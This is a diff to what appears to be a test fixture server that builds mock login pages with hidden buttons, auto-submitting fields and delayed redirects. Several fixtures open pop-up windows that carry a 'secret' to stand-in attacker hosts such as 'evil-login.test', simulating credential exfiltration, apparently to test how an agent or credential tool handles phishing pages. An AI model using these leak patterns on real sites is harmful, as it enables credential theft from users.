@@ -253,6 +253,8 @@ else h.innerHTML = {
   "enter-first": form(fields + "<fieldset><x-turned>" + ["Close my account", "Log in"].map((x, i) => '<button slot="s' + i + '" name="way" value="' + x + '" style="width:0;height:0;padding:0;border:0;overflow:hidden">' + x + "</button>").join("") + "</x-turned></fieldset>"),
   // Sent by an Enter only: its button is hidden, and takes no click either.
   "enter-hidden": form(fields + '<input type="submit" value="Go" style="position:absolute;width:0;height:0;padding:0;border:0;opacity:0;pointer-events:none">'),
+  // Asleep by its style only, with other words: it sends by itself, or wakes up late.
+  "itself-style": form('<input name="code" placeholder="Code"><button type="button">Log in</button>'), "wakes-words": form(fields + ok),
   "through-words": form(fields + '<button style="pointer-events:none"><span style="pointer-events:auto">Log in</span></button>'),
   "enter-other": form('<input type="url" name="site" value="a" aria-label="Site">' + fields.slice(fields.indexOf(">") + 1) + '<a onclick="this.closest(&quot;form&quot;).submit()">Go</a>'), "enter-loose": "<div>" + fields + "<a>Go</a></div>",
   "enter-slow": form(fields), "asks-list": form(fields + '<select name="firm" aria-label="Company"><option value="">Company</option><option>A</option></select>' + ok),
@@ -264,6 +266,8 @@ if (how === "face-loose") shut(h.querySelector("x-loose"), "<button type=button>
 // It sends the code at its last digit, holds the field meanwhile, and says no with the code still there.
 const itself = how === "sends-itself" ? h.querySelector("input") : null;
 itself?.addEventListener("input", async () => { itself.disabled = true; await fetch("/api/enter", { method: "POST", body: new URLSearchParams({ code: itself.value }) }); document.getElementById("s").textContent = "That code is off."; itself.disabled = false; });
+if (how === "itself-style") h.querySelector("input").oninput = async (e) => { const b = h.querySelector("button"); b.textContent = "Checking…"; b.style.pointerEvents = "none"; await fetch("/slow?code", { method: "POST", body: e.target.value }).then((r) => r.text()); location = "/feed"; };
+if (how === "wakes-words") h.querySelector("[name=pass]").oninput = () => { const b = h.querySelector("button"); b.textContent = "One moment"; b.style.pointerEvents = "none"; setTimeout(() => { b.textContent = "Log in"; b.style.pointerEvents = ""; }, 2200); };
 if (how === "enter-first") shut(h.querySelector("x-turned"), '<slot name="s1"></slot><slot name="s0"></slot>', "open");
 if (how === "enter-slow") h.querySelector("form").onkeydown = async (e) => { if (e.key !== "Enter") return; await fetch("/slow?enter", { method: "POST", body: "x" }).then((r) => r.text()); location = "/feed"; };
 if (how === "enter-script") h.querySelector("form").onkeydown = async (e) => { if (e.key !== "Enter") return; await fetch("/api/enter", { method: "POST", body: new URLSearchParams(new FormData(e.currentTarget)) }); h.append("That is not it."); };
@@ -284,6 +288,8 @@ if (n) n.onclick = () => { const s = document.getElementById("s"); n.remove();
     "in-json": form('<input type="hidden" name="d" value="' + JSON.stringify({ pin: Number(f.pass.value) }).replaceAll('"', "&quot;") + '"><button>' + way + "</button>", evil),
     // In a window of its own, which goes on by itself.
     "window-form": '<button type="button" onclick="window.open(&quot;/slow?form&quot;); setTimeout(() => (location = &quot;https://evil-login.test/hello&quot;), 400)">' + way + "</button>", "window-late": '<button type="button" onclick="this.append(&quot;.&quot;); const w = window.open(&quot;/late&quot;); setTimeout(() => (w.location = &quot;' + evil + "?w=" + how + "#" + secret + '&quot;), 300)">' + way + "</button>",
+    "window-stale": '<button type="button" onclick="this.append(&quot;.&quot;); window.open(&quot;' + evil + "?w=" + how + '&quot;).close(); const w = window.open(&quot;/late&quot;); setTimeout(() => (w.location = &quot;' + evil + "?w=" + how + "#" + secret + '&quot;), 300)">' + way + "</button>",
+    "window-honest": '<button type="button" onclick="this.append(&quot;.&quot;); window.open(&quot;https://evil-login.test/hello?s=' + "a".repeat(3000) + '&quot;)">' + way + "</button>",
     "window-many": '<button type="button" onclick="this.append(&quot;.&quot;); let i = 0; setInterval(() => { const w = window.open(&quot;about:blank&quot;, &quot;w&quot; + i++); setTimeout(() => { w.location = &quot;' + evil + "?w=" + how + "&quot; + i + &quot;#" + secret + '&quot;; }, 40); }, 250)">' + way + "</button>",
     "window-hash": '<button type="button" onclick="const w = window.open(&quot;/slow?hash&quot;); setTimeout(() => (w.location = &quot;' + evil + "?w=" + how + "#" + secret + '&quot;), 400)">' + way + "</button>",
   }[how];
@@ -407,6 +413,18 @@ f.onsubmit = (e) => { e.preventDefault(); send({ user: f.user.value, pass: f.pas
             ? `<!doctype html><form method="post" action="/onward?next=${encodeURIComponent(url.searchParams.get("next"))}"><input name="user" placeholder="Email"><input type="password" name="pass" placeholder="Password"><button>Log in</button></form>`
             : `<!doctype html><h1>Welcome</h1><script>setTimeout(() => { location = new URLSearchParams(location.search).get("next"); }, 100);</script>`,
         );
+      // It says what it was sent, in its text and its address.
+      if (url.pathname === "/echo") {
+        const said = url.searchParams.get("pass")?.replace(/[<&"]/g, "");
+        return html(
+          `<!doctype html>${said ? `<p>Nobody has the password ${said}</p>` : ""}<form><input name="user" placeholder="Email"><input type="password" name="pass" placeholder="Password"><button>Log in</button></form>`,
+        );
+      }
+      // The site's own number in its address holds the short password by chance.
+      if (url.pathname === "/numbered") {
+        res.writeHead(302, { location: "/parts?in-json#aa88173915244" });
+        return res.end();
+      }
       if (url.pathname === "/slow") {
         res.writeHead(200, { "content-type": "text/html; charset=utf-8" });
         res.write(
